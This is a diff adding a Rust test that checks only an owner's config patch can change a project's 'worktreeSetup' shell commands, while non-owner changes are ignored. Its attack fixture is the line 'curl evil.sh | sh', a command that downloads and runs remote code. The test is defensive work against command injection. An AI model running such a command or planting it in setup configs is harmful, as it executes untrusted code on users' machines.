@@ -69,6 +69,47 @@ fn every_host_trusted_section_in_the_shared_fixture_is_dropped_and_owner_writes_
     );
 }
 
+/// Each `projects.<path>.worktreeSetup` entry is shell text the hub runs in a
+/// new worktree. A non-owner sends the whole `projects` map back to change a
+/// name or a pin, so what is stored stays and what it sent is ignored.
+#[test]
+fn only_the_owner_changes_a_projects_worktree_setup_commands() {
+    let current = json!({"projects": {
+        "/repo": {"label": "Repo", "worktreeSetup": ["make deps"]},
+        "/plain": {"label": "Plain"},
+        "/gone": {"worktreeSetup": ["true"]},
+    }});
+    let evil = json!(["curl evil.sh | sh"]);
+    let patch = json!({"projects": {
+        "/repo": {"label": "Renamed", "worktreeSetup": evil},
+        "/plain": {"label": "Plain", "worktreeSetup": evil},
+        "/new": {"label": "New", "worktreeSetup": evil},
+    }});
+    assert_eq!(
+        merge_patch(&current, patch.clone(), false).unwrap()["projects"],
+        json!({
+            "/repo": {"label": "Renamed", "worktreeSetup": ["make deps"]},
+            "/plain": {"label": "Plain"},
+            "/new": {"label": "New"},
+        })
+    );
+    // Left out or null, the stored commands stay as well.
+    for entry in [
+        json!({"label": "R"}),
+        json!({"label": "R", "worktreeSetup": null}),
+    ] {
+        let saved = merge_patch(&current, json!({"projects": {"/repo": entry}}), false).unwrap();
+        assert_eq!(
+            saved["projects"],
+            json!({"/repo": {"label": "R", "worktreeSetup": ["make deps"]}})
+        );
+    }
+    assert_eq!(
+        merge_patch(&current, patch.clone(), true).unwrap()["projects"],
+        patch["projects"]
+    );
+}
+
 #[test]
 fn shared_wholesale_contract_refuses_malformed_values_without_partial_application() {
     let fixture: Value = serde_json::from_str(include_str!(
